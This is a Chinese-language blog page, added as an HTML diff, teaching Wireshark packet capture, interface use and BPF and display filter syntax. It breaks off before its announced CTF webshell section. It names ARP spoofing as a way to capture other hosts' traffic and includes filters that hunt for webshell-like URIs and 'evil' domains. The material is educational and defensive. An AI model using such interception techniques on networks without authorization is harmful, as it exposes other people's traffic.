@@ -1,0 +1,1057 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Wireshark使用与报文信息含义及陇剑杯杂项webshell题 | choco</title><meta name="author" content="Teaaa"><meta name="copyright" content="Teaaa"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="个人认为重在三点：  理解各数据包含义； 理解工具特定字段、参数含义； 理解数据包之间的逻辑。  基础用法用法、用法含义其次。 CONTENT 简介 工作原理 基础操作 数据包含义 陇剑杯 2021 计网基础 树形展开协议栈 HTTP环境下的树形展开协议栈 追踪 HTTP 流   TCP 三握四挥 数据包着色 [陇剑杯 2021] webshell  简介Wireshark 是开源免费、跨平台的网">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Wireshark使用与报文信息含义及陇剑杯杂项webshell题">
+<meta property="og:url" content="http://example.com/Wireshark/index.html">
+<meta property="og:site_name" content="choco">
+<meta property="og:description" content="个人认为重在三点：  理解各数据包含义； 理解工具特定字段、参数含义； 理解数据包之间的逻辑。  基础用法用法、用法含义其次。 CONTENT 简介 工作原理 基础操作 数据包含义 陇剑杯 2021 计网基础 树形展开协议栈 HTTP环境下的树形展开协议栈 追踪 HTTP 流   TCP 三握四挥 数据包着色 [陇剑杯 2021] webshell  简介Wireshark 是开源免费、跨平台的网">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://example.com/img/head.jpg">
+<meta property="article:published_time" content="2026-12-24T17:09:08.038Z">
+<meta property="article:modified_time" content="2026-12-24T17:29:50.588Z">
+<meta property="article:author" content="Teaaa">
+<meta property="article:tag" content="wireshark">
+<meta property="article:tag" content="CTF">
+<meta property="article:tag" content="流量分析">
+<meta property="article:tag" content="HTTP">
+<meta property="article:tag" content="TCP">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://example.com/img/head.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Wireshark使用与报文信息含义及陇剑杯杂项webshell题",
+  "url": "http://example.com/Wireshark/",
+  "image": "http://example.com/img/head.jpg",
+  "datePublished": "2026-12-24T17:09:08.038Z",
+  "dateModified": "2026-12-24T17:29:50.588Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Teaaa",
+      "url": "http://www.baidu.com"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/nailong.jpg"><link rel="canonical" href="http://example.com/Wireshark/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.1.260810"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        try {
+          const data = { value }
+
+          if (ttl != null) {
+            data.expiry = Date.now() + ttl * 86400000
+          }
+
+          localStorage.setItem(key, JSON.stringify(data))
+        } catch (e) {
+          console.error(e)
+        }
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":true,"top_n_per_article":-1,"unescape":false,"pagination":{"enable":true,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":true},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Wireshark使用与报文信息含义及陇剑杯杂项webshell题',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><style>
+  /* 明亮模式 */
+  #body-wrap #recent-posts > .recent-post-item,
+  #body-wrap .recent-post-item,
+  #body-wrap #aside-content .card-widget,
+  #body-wrap .layout > div:first-child:not(.recent-posts),
+  #body-wrap #nav .menus_items .menus_item .menus_item_child,
+  #body-wrap #pagination .page-number:not(.current),
+  #body-wrap #pagination .extend {
+      background: rgba(255, 255, 255, 0.95);
+      backdrop-filter: blur(2px);
+      -webkit-backdrop-filter: blur(2px);
+      border: 1px solid rgba(255, 255, 255, 0.85);
+      box-shadow: 0 8px 16px -4px rgba(138, 138, 138, 0.15);
+      transition: background 0.3s ease, border 0.3s ease, box-shadow 0.3s ease;
+  }
+  #body-wrap #pagination .page-number:not(.current):hover,
+  #body-wrap #pagination .extend:hover {
+      background: #ff7142d2;
+      border-color: #ff7142d2;
+      color: #fff;
+  }
+  /* 夜间模式 */
+  html[data-theme="dark"] #body-wrap #recent-posts > .recent-post-item,
+  html[data-theme="dark"] #body-wrap .recent-post-item,
+  html[data-theme="dark"] #body-wrap #aside-content .card-widget,
+  html[data-theme="dark"] #body-wrap .layout > div:first-child:not(.recent-posts),
+  html[data-theme="dark"] #body-wrap #nav .menus_items .menus_item .menus_item_child,
+  html[data-theme="dark"] #body-wrap #pagination .page-number:not(.current),
+  html[data-theme="dark"] #body-wrap #pagination .extend {
+      background: rgba(30, 30, 30, 0.6);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      box-shadow: 0 8px 16px -4px rgba(0, 0, 0, 0.2);
+  }
+  /*亮色模式强制文字颜色*/
+  .recent-post-item .article-title{
+    color:#111 !important;
+  }
+  .recent-post-item .article-meta-wrap,
+  .recent-post-item .content{
+      color:#222 !important;
+  }
+  /*夜间模式文字颜色*/
+  html[data-theme="dark"] .recent-post-item .article-title{
+    color:#f1f1f1 !important;
+  }
+  html[data-theme="dark"] .recent-post-item .article-meta-wrap,
+  html[data-theme="dark"] .recent-post-item .content{
+    color:#dddddd !important;
+  }
+
+  code:not(pre > code) {
+    color: #c94848 !important;  /* 深紫：#7c3aed */
+  }
+
+  
+</style>
+<meta name="generator" content="Hexo 7.3.0"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/dahai.jpg);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/head.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">56</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">55</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fa fa-folder-open"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fa fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/links/"><i class="fa-fw fa fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" target="_blank" rel="noopener" href="http://www.baidu.com"><i class="fa-fw fa fa-circle"></i><span> 虫洞</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background: transparent;"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/img/yuan.png" alt="Logo"><span class="site-name">choco</span></a><a class="nav-page-title" href="/"><span class="site-name">Wireshark使用与报文信息含义及陇剑杯杂项webshell题</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fa fa-folder-open"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fa fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/links/"><i class="fa-fw fa fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" target="_blank" rel="noopener" href="http://www.baidu.com"><i class="fa-fw fa fa-circle"></i><span> 虫洞</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">Wireshark使用与报文信息含义及陇剑杯杂项webshell题</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-24T17:09:08.038Z" title="发表于 2026-12-25 01:09:08">2026-12-25</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-24T17:29:50.588Z" title="更新于 2026-12-25 01:29:50">2026-12-25</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">11200</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>44 分钟</span></span><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><p>个人认为重在三点：</p>
+<ul>
+<li>理解各数据包含义；</li>
+<li>理解工具特定字段、参数含义；</li>
+<li>理解数据包之间的逻辑。</li>
+</ul>
+<p>基础用法用法、用法含义其次。</p>
+<h2 id="CONTENT"><a href="#CONTENT" class="headerlink" title="CONTENT"></a>CONTENT</h2><ul>
+<li>简介</li>
+<li>工作原理</li>
+<li>基础操作</li>
+<li>数据包含义<ul>
+<li>陇剑杯 2021</li>
+<li>计网基础</li>
+<li>树形展开协议栈</li>
+<li>HTTP环境下的树形展开协议栈</li>
+<li>追踪 HTTP 流</li>
+</ul>
+</li>
+<li>TCP 三握四挥</li>
+<li>数据包着色</li>
+<li>[陇剑杯 2021] webshell</li>
+</ul>
+<h1 id="简介"><a href="#简介" class="headerlink" title="简介"></a>简介</h1><p>Wireshark 是开源免费、跨平台的<strong>网络协议分析器（Packet Analyzer）</strong>，即抓包工具；它捕获网卡上的数据包，逐层解析协议内容，是网工、安全人员、CTF 流量题最常用工具之一</p>
+<h2 id="简史与基础信息"><a href="#简史与基础信息" class="headerlink" title="简史与基础信息"></a>简史与基础信息</h2><h3 id="简史"><a href="#简史" class="headerlink" title="简史"></a>简史</h3><ul>
+<li>作者 Gerald Combs，1998 年最初叫 Ethereal；2006 年商标原因改名 Wireshark<a target="_blank" rel="noopener" href="https://handwiki.org/wiki/Software:Wireshark?f_link_type=f_linkinlinenote&flow_extra=eyJpbmxpbmVfZGlzcGxheV9wb3NpdGlvbiI6MCwiZG9jX3Bvc2l0aW9uIjowLCJkb2NfaWQiOiIyZDBhOGUxODExZGMyOTIwLTg2Yzk5MzlhMmViZDcwYWIifQ==">HandWiki</a>。</li>
+<li>开源协议：GPL，C&#x2F;C+++Lua 开发；Windows 依赖 Npcap，Linux&#x2F;macOS 底层是 libpcap，支持 BPF 过滤。</li>
+<li>配套工具：<code>tshark</code>（命令行版，适合脚本批量分析 PCAP，CTF 常用）、editcap、mergecap 等。</li>
+<li>支持解析数千种协议：以太网、IP、TCP&#x2F;UDP、DNS、HTTP、TLS、FTP、SMB 乃至工控协议。</li>
+<li>它<strong>默认只观测流量，不主动发包、不自动告警</strong>，不是 IDS。</li>
+</ul>
+<h3 id="两类过滤器"><a href="#两类过滤器" class="headerlink" title="两类过滤器"></a>两类过滤器</h3><h3 id="Capture-Filter-捕获过滤器（BPF-语法）"><a href="#Capture-Filter-捕获过滤器（BPF-语法）" class="headerlink" title="Capture Filter 捕获过滤器（BPF 语法）"></a>Capture Filter 捕获过滤器（BPF 语法）</h3><p>抓包之前设置；不符合的包直接丢弃，不会存入文件，节省资源。示例：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">tcp port 80</span><br><span class="line">host 192.168.1.100</span><br></pre></td></tr></table></figure>
+
+<h3 id="Display-Filter-显示过滤器（Wireshark-专用语法）"><a href="#Display-Filter-显示过滤器（Wireshark-专用语法）" class="headerlink" title="Display Filter 显示过滤器（Wireshark 专用语法）"></a>Display Filter 显示过滤器（Wireshark 专用语法）</h3><p>包已经全部抓到，只是隐藏不匹配条目，可以随时改。CTF 分析最常用：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">http</span><br><span class="line">ip.addr == 10.0.0.5</span><br><span class="line">tcp.flags.syn == 1</span><br></pre></td></tr></table></figure>
+
+<h3 id="核心功能清单"><a href="#核心功能清单" class="headerlink" title="核心功能清单"></a>核心功能清单</h3><ul>
+<li>实时抓包，打开、保存、合并、裁剪 <code>.pcap</code> &#x2F; <code>.pcapng</code> 流量文件（CTF 给的流量包就是这类）。</li>
+<li>协议解码、流重组：TCP Follow Stream（追踪流，看完整会话，找木马通信、账号密码）。</li>
+<li>导出对象：HTTP 上传下载文件、TFTP 文件，在 Web 木马流量分析中非常关键。</li>
+<li>统计：会话统计、端点、包长度分布、I&#x2F;O 图表，用来识别异常通信。</li>
+<li>着色规则：按协议、异常标记颜色，快速定位重传、RST、异常包。</li>
+<li>名称解析：IP→域名、端口→服务名，可关闭避免干扰。</li>
+<li>支持 Lua 插件扩展解析。</li>
+</ul>
+<h3 id="典型应用场景"><a href="#典型应用场景" class="headerlink" title="典型应用场景"></a>典型应用场景</h3><ul>
+<li><strong>网络排障</strong>：丢包、延迟、TCP 重传、DNS 解析慢、端口不通。</li>
+<li><strong>安全应急 &amp; CTF 流量分析（你刚才那道题的场景）</strong>：找登录密码、webshell、C2 地址、Socks5、恶意行为。</li>
+<li><strong>协议开发调试</strong>：验证自研程序通信是否符合规范。</li>
+<li><strong>教学学习</strong>：直观观察三次握手、DNS 查询、HTTP 请求响应。</li>
+</ul>
+<h3 id="局限与合规提醒"><a href="#局限与合规提醒" class="headerlink" title="局限与合规提醒"></a>局限与合规提醒</h3><ul>
+<li>HTTPS&#x2F;TLS 流量默认密文，拿不到明文内容；</li>
+<li>跨交换机环境不能直接嗅探别人流量；</li>
+<li><strong>未经授权抓取他人网络流量属于违规违法，只在自己拥有权限的环境、靶场、CTF 比赛中使用。</strong></li>
+</ul>
+<hr>
+<h1 id="工作原理"><a href="#工作原理" class="headerlink" title="工作原理"></a>工作原理</h1><h2 id="原理"><a href="#原理" class="headerlink" title="原理"></a>原理</h2><p>Wireshark 依靠底层抓包库（旧版 WinPcap，现在 Windows 常用 Npcap；Linux&#x2F;macOS 使用 libpcap）作为接口，和网卡交互，完成报文捕获。</p>
+<p>网卡默认只接收目的 MAC 是本机的帧；开启捕获后，网卡进入对应模式：</p>
+<ul>
+<li><strong>混杂模式（有线网卡）</strong>：网卡会把收到的帧交给驱动，再由驱动把数据包副本交给 Wireshark；</li>
+<li><strong>监控模式（无线网卡专属）</strong>：只有无线网卡开启该模式，才能拿到完整无线帧。</li>
+</ul>
+<p>按网络环境区分：</p>
+<ul>
+<li><strong>单机环境</strong>：Wireshark 直接抓取本机网卡收发的流量。</li>
+<li><strong>交换机环境</strong>：交换机基于 MAC 地址转发数据，默认情况下 Wireshark 只能看到本机的流量；想要抓取局域网内其他主机流量，常见方式：<ul>
+<li><strong>端口镜像</strong>：配置交换机，把其他端口流量复制转发到运行 Wireshark 的主机网卡；</li>
+<li><strong>ARP 欺骗</strong>：伪装其他终端的 MAC 地址，诱导流量经过本机（必须在合规授权环境下使用）。</li>
+</ul>
+</li>
+</ul>
+<blockquote>
+<p>补充说明：</p>
+<ul>
+<li>Wireshark 拿到 TLS 加密流量时，默认无法读取应用层明文负载，但五元组、握手包、包时序等元信息仍然可以分析；提供对应的密钥文件后才可以解密查看内容。</li>
+<li>混杂模式不等于一定能抓到别人的包，交换机的隔离转发机制依然起限制作用。</li>
+</ul>
+</blockquote>
+<h2 id="抓包与界面介绍"><a href="#抓包与界面介绍" class="headerlink" title="抓包与界面介绍"></a>抓包与界面介绍</h2><h3 id="选择网卡"><a href="#选择网卡" class="headerlink" title="选择网卡"></a>选择网卡</h3><p>首先打开 Wireshark 后，会直接进入<strong>网卡选择界面</strong>，WLAN 是我们连接无线的网卡，我们抓下这个网卡的流量，双击网卡名，自动开始抓包</p>
+<h3 id="停止抓包"><a href="#停止抓包" class="headerlink" title="停止抓包"></a>停止抓包</h3><p>点击左上角的<strong>红色按钮</strong>，可以停止抓包</p>
+<h3 id="保存数据"><a href="#保存数据" class="headerlink" title="保存数据"></a>保存数据</h3><p>点击右上角的<strong>文件</strong>，选择<strong>保存</strong> ，可以保存抓包的数据，也可以直接点击工具栏的保存按钮</p>
+<img src="/img/shark02.png">
+
+<h3 id="界面介绍"><a href="#界面介绍" class="headerlink" title="界面介绍"></a>界面介绍</h3><p>Wireshark 的主界面包含 6 个部分:</p>
+<ul>
+<li>菜单栏：用于调试、配置</li>
+<li>工具栏：常用功能的快捷方式</li>
+<li>过滤栏：指定过滤条件，过滤数据包</li>
+<li>数据包列表：核心区域，每一行就是一个数据包</li>
+<li>数据包详情：数据包的详细数据</li>
+<li>数据包字节：数据包对应的字节流，二进制</li>
+</ul>
+<blockquote>
+<p>按照界面最大的三个部分分：</p>
+<ul>
+<li><strong>包列表（上）</strong>：序号、时间、源、目的、协议、长度、Info（Wireshark 自动分析提示，如重传、SYN）。</li>
+<li><strong>包详情（中）</strong>：树形展开协议栈：Frame → Ethernet → IPv4&#x2F;IPv6 → TCP&#x2F;UDP → 应用层，每个字段都可以右键作为过滤条件。</li>
+<li><strong>字节面板（下）</strong>：原始十六进制 + ASCII，CTF 中的提取隐藏数据经常看此处。</li>
+</ul>
+</blockquote>
+<hr>
+<h1 id="基础操作"><a href="#基础操作" class="headerlink" title="基础操作"></a>基础操作</h1><img src="/img/shark01.png">
+
+<h2 id="调整界面大小"><a href="#调整界面大小" class="headerlink" title="调整界面大小"></a>调整界面大小</h2><p>工具栏中的三个【放大镜】图标，可以调整主界面数据的大小。 从左到右依次是：放大、缩小、还原默认大小。</p>
+<h2 id="设置显示列"><a href="#设置显示列" class="headerlink" title="设置显示列"></a>设置显示列</h2><p>数据包列表是最常用的模块之一，列表中有默认显示的列，我们可以添加、删除、修改显示的列。</p>
+<ul>
+<li><strong>添加显示列</strong> if 想要在数据列表中显示某一个字段，左键选中想要添加为列的字段，右键选择【应用为列】；也可以选中字段，快捷键 <code>Ctrl + Shift + I</code> 完成操作，添加后字段会在数据包列表展示。</li>
+<li><strong>隐藏显示列</strong> 在列名栏任意位置右键，取消对应列名的【勾选】，即可暂时隐藏该列。</li>
+<li><strong>删除显示列</strong> 在目标列的列名位置右键，点击最下方的【Remove this Column】。</li>
+</ul>
+<blockquote>
+<p>注意：隐藏列在列栏任意位置右键即可；删除列必须点对应列名，防止误删。</p>
+</blockquote>
+<p>操作简单，图略</p>
+<h2 id="设置时间"><a href="#设置时间" class="headerlink" title="设置时间"></a>设置时间</h2><p>数据包列表的时间列默认格式不方便阅读，可以自行调整。 点击菜单栏【视图】→【时间显示格式】，选择需要的格式。</p>
+<p>操作简单，图略</p>
+<h2 id="标记数据包"><a href="#标记数据包" class="headerlink" title="标记数据包"></a>标记数据包</h2><p>对重点数据包高亮标记，方便后续查找。 选中数据包，右键选择【标记 &#x2F; 取消标记】；快捷键 <code>Ctrl + M</code>，按两次切换标记 &#x2F; 取消标记。</p>
+<h2 id="导出数据包"><a href="#导出数据包" class="headerlink" title="导出数据包"></a>导出数据包</h2><p>直接保存是保存全部抓包数据，如果只需要部分包，可以使用导出特定分组功能。</p>
+<ul>
+<li><strong>导出单个数据包</strong> 选中目标数据包 →【文件】→【导出特定分组】→ 选择 <code>Selected packets only</code>。</li>
+<li><strong>导出多个数据包</strong> 先把所有需要的包打上标记 →【文件】→【导出特定分组】→ 选择 <code>Marked packets only</code>。</li>
+</ul>
+<h2 id="开启混杂模式"><a href="#开启混杂模式" class="headerlink" title="开启混杂模式"></a>开启混杂模式</h2><p>补充说明：混杂模式不等于一定能抓到其他主机流量，交换机基于 MAC 转发，默认隔离其他主机流量，仅在端口镜像、授权流量转发等场景配合使用；无线网卡对应的是监控模式。</p>
+<p>默认情况下网卡只接收目的 MAC 是本机的帧，丢弃其他 MAC 的数据包。开启混杂模式后，网卡会接收更多帧交由 Wireshark 解析。 操作：菜单栏【捕获】→【选项】→ 勾选「在所有接口上使用混杂模式」。</p>
+<hr>
+<h1 id="过滤器操作"><a href="#过滤器操作" class="headerlink" title="过滤器操作"></a>过滤器操作</h1><p>过滤器是 Wireshark 的核心功能。分为抓包过滤器、显示过滤器，二者逻辑不一样：</p>
+<ul>
+<li><strong>Capture Filter（捕获过滤器，BPF）</strong>：抓包前置过滤。不匹配的包直接不进内存、不保存，适合流量很大的时候减轻压力；语法是 BPF，限制比较多，不能写协议内部字段。</li>
+<li><strong>Display Filter（显示过滤器）</strong>：包已经抓下来了，只是隐藏。功能强、灵活，支持协议字段提取，日常排障、恶意流量分析、CTF 绝大多数场景都用这个。</li>
+</ul>
+<h2 id="抓包过滤器"><a href="#抓包过滤器" class="headerlink" title="抓包过滤器"></a>抓包过滤器</h2><p>采用 BPF（Berkeley Packet Filter，伯克利封包过滤器）语法。</p>
+<h3 id="1、BPF-语法四大要素"><a href="#1、BPF-语法四大要素" class="headerlink" title="1、BPF 语法四大要素"></a>1、BPF 语法四大要素</h3><ul>
+<li>类型 Type：<code>host</code>（主机）、<code>net</code>（网段）、<code>port</code>（端口）</li>
+<li>方向 Dir：<code>src</code>（源地址）、<code>dst</code>（目标地址）</li>
+<li>协议 Proto：<code>tcp</code>、<code>udp</code> 等网络协议</li>
+<li>逻辑运算符：与 <code>&amp;&amp;</code>、或 <code>||</code>、非 <code>!</code></li>
+</ul>
+<p>示例：</p>
+<ul>
+<li><code>src host 192.168.31.1</code>：抓取源 IP 为 192.168.31.1 的数据包</li>
+<li><code>tcp || udp</code>：抓取 TCP 或者 UDP 协议的数据包</li>
+</ul>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">host 10.0.0.5                # 源或目的是这个IP</span><br><span class="line">src host 10.0.0.5            # 源IP</span><br><span class="line">dst host 10.0.0.5            # 目的IP</span><br><span class="line">port 8080                    # 源或目的端口 8080</span><br><span class="line">tcp port 22                  # TCP 22</span><br><span class="line">udp port 53                  # DNS</span><br><span class="line">!arp                         # 排除ARP包</span><br><span class="line">tcp &amp;&amp; port 443 &amp;&amp; host 1.1.1.1</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>BPF 不支持 <code>http</code>、<code>tls</code> 这种应用层名字，也不能写 <code>http.request.method</code>。</p>
+</blockquote>
+<h3 id="2、使用方式"><a href="#2、使用方式" class="headerlink" title="2、使用方式"></a>2、使用方式</h3><p>先停止抓包 →【捕获】→【选项】→ 在底部输入框填写过滤语句，再开始抓包。 提示：输入框语法自检，绿色代表语法正确，红色代表语法错误。</p>
+<h2 id="显示过滤器"><a href="#显示过滤器" class="headerlink" title="显示过滤器"></a>显示过滤器</h2><p>抓包过程中或者抓包结束后都可以使用。</p>
+<h3 id="1、语法五大要素"><a href="#1、语法五大要素" class="headerlink" title="1、语法五大要素"></a>1、语法五大要素</h3><ul>
+<li>IP 地址：<code>ip.addr</code>、<code>ip.src</code>、<code>ip.dst</code>（<code>ip.addr == 192.168.1.10  # 源或目的是这个IP</code>）</li>
+<li>端口：<code>tcp.port</code>、<code>tcp.srcport</code>、<code>tcp.dstport</code></li>
+<li>协议：<code>tcp</code>、<code>udp</code>、<code>http</code></li>
+<li>比较运算符：<code>&gt;</code>、<code>&lt;</code>、<code>==</code>、<code>&gt;=</code>、<code>&lt;=</code>、<code>!=</code></li>
+<li>逻辑运算符：<code>and</code>、<code>or</code>、<code>not</code>、<code>xor</code>（有且仅有一个条件满足）</li>
+</ul>
+<p>示例：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line">ip.src == 192.168.1.10</span><br><span class="line">ip.dst == 192.168.1.20</span><br><span class="line">ip.addr == 192.168.1.10     # 源或目的是这个IP</span><br><span class="line"></span><br><span class="line">tcp.port == 443</span><br><span class="line">udp.port == 53</span><br><span class="line">tcp.srcport == 12345</span><br><span class="line">tcp.dstport == 80</span><br><span class="line"></span><br><span class="line">http</span><br><span class="line">http contains &quot;login&quot;</span><br><span class="line">http.request.method == &quot;POST&quot;</span><br><span class="line">http.request.uri contains &quot;shell&quot;</span><br><span class="line">tls</span><br><span class="line">dns</span><br><span class="line">dns.qry.name contains &quot;evil&quot;</span><br><span class="line"></span><br><span class="line">tcp.flags.syn == 1</span><br><span class="line">tcp.flags.rst == 1</span><br><span class="line">tcp.flags.fin == 1</span><br><span class="line"></span><br><span class="line">ip.addr == 10.0.0.5 and http</span><br><span class="line">http.request.method == &quot;POST&quot; and ip.src == 192.168.1.10</span><br><span class="line">dns and not ip.src == 8.8.8.8</span><br></pre></td></tr></table></figure>
+
+
+
